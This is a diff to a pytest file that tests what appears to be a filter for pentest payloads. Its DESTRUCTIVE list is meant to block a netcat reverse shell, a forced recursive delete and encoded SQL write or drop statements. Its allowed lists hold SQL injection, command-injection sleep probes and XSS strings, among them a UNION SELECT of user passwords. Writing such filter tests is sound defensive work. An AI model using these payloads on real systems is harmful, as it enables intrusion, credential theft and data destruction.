@@ -28,6 +28,30 @@ DESTRUCTIVE = [
     ("nc 10.0.0.1 4444 -e /bin/sh", "persistence"),
     # Regression: destructive_fs long options
     ("rm --recursive --force /var/www", "destructive_fs"),
+    # F4: SQL write verbs are denied unconditionally — no WHERE clause rescues them
+    ("delete from t where 2=2", "destructive_db"),
+    ("DELETE FROM t WHERE id>0", "destructive_db"),
+    ("UPDATE t SET a=1 WHERE id=1", "destructive_db"),
+    ("INSERT INTO users VALUES(1,'x')", "destructive_db"),
+    # F3: pre-encoded destructive payloads (the payload_smith encodes too)
+    ("DROP%20TABLE x", "destructive_db"),
+    ("DROP%2520TABLE%2520x", "destructive_db"),
+    ("&#x44;&#x52;&#x4f;&#x50; TABLE x", "destructive_db"),
+    ("\\u0044\\u0052\\u004f\\u0050 TABLE x", "destructive_db"),
+    ("DR/**/OP TABLE x", "destructive_db"),
+    # F1: a genuine DoS-length sleep is still a DoS (SLEEP(60)/SLEEP(0xA) above)
+    ("; sleep 300", "availability"),
+]
+
+# F1: the canonical command-injection timing oracle, with the punctuation that
+# real-world injection contexts glue onto the argument.
+SLEEP_PROOFS = [
+    "'; sleep 5;'",
+    "`sleep 5`;",
+    "sleep 5;id",
+    'POST /a\n\n{"cmd":"sleep 5;"}',
+    "GET /p?h=127.0.0.1;sleep%205 HTTP/1.1",
+    "sleep${IFS}5",
 ]
 
 ALLOWED = [
@@ -38,9 +62,17 @@ ALLOWED = [
     "'\"><img src=x onerror=1>",
     "{{7*7}}",
     "; whoami",
-    "'; UPDATE users SET a=1 WHERE id=1;--",
-    "'; DELETE FROM users WHERE id=42;--",
+    # union / boolean / timing proofs — every legitimate SQLi oracle, none of which
+    # needs a write verb (F4 denies DELETE/UPDATE/DROP/TRUNCATE/INSERT outright)
+    "' UNION SELECT username,password FROM users--",
+    "' OR 1=1--",
+    "1' AND SUBSTRING(version(),1,1)='8",
 ]
+
+
+@pytest.mark.parametrize("payload", SLEEP_PROOFS)
+def test_sleep_timing_proofs_are_allowed(payload):
+    assert check(payload) is None
 
 
 @pytest.mark.parametrize("payload,rule", DESTRUCTIVE)
